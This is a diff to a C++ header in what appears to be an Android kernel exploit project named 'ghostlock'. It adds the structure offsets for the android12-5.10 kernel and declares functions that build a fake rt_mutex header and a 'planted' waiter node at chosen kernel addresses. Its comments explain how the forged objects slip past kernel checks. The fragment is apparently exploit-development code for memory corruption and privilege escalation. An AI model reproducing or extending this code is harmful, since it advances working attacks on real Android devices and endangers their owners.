@@ -59,6 +59,40 @@ namespace ghostlock::memory {
         std::span<std::byte> buffer, std::size_t waiter_offset,
         std::size_t task_offset, std::size_t lock_offset, std::uintptr_t fake_task,
         std::uintptr_t fake_lock) noexcept;
+
+    /* pass6.5 (DIAGNOSIS10 §2-3): walk-safe fake rt_mutex header and planted
+     * waiter node, encoded from the VERIFIED android12-5.10 semantics:
+     * struct rt_mutex { wait_lock +0x00, waiters.rb_node +0x08,
+     * rb_leftmost +0x10, owner +0x18 } (non-debug); struct rt_mutex_waiter
+     * { tree_entry +0x00, pi_tree_entry +0x18, task +0x30, lock +0x38,
+     * prio +0x40, deadline +0x48 }; RB_RED=0/RB_BLACK=1; the single-node
+     * root encoding is NULL|RB_BLACK = 1 (rb_link_node parent-raw then
+     * __rb_insert's root case), NOT a parent pointer. */
+    inline constexpr std::size_t kRtMutexHeaderBytes = 0x20;
+    inline constexpr std::size_t kRtMutexWaiterNodeBytes = 0x50;
+
+    struct RtMutexHeaderSpec final {
+        std::uintptr_t waiter_node = 0; /* kernel VA of the planted node */
+        std::uintptr_t owner = 0;       /* 0: the verified [9] clean exit */
+    };
+
+    struct RtMutexWaiterSpec final {
+        std::uintptr_t node_va = 0; /* this node's kernel VA */
+        std::uintptr_t lock = 0;     /* its fake lock VA (BUG_ON(w->lock==lock)) */
+        std::uintptr_t task = 0;    /* wake target (init_task => no-op) */
+        uint32_t prio = 0;          /* == deposit prio => insert right => no wake */
+    };
+
+    /* +0x00 wait_lock=0 (qspinlock unlocked: __ARCH_SPIN_LOCK_UNLOCKED
+     * .val = 0), +0x08 rb_node = +0x10 rb_leftmost = waiter_node, +0x18
+     * owner. */
+    [[nodiscard]] bool build_rt_mutex_header(
+        std::span<std::byte> header, const RtMutexHeaderSpec &spec) noexcept;
+
+    /* tree_entry = single-node root {1, 0, 0}; pi_tree_entry RB_CLEAR_NODE'd
+     * (self-parent => any dequeue_pi early-returns); task/lock/prio/deadline. */
+    [[nodiscard]] bool build_rt_mutex_waiter_node(
+        std::span<std::byte> node, const RtMutexWaiterSpec &spec) noexcept;
 } // namespace ghostlock::memory
 
 namespace ghostlock::memory {
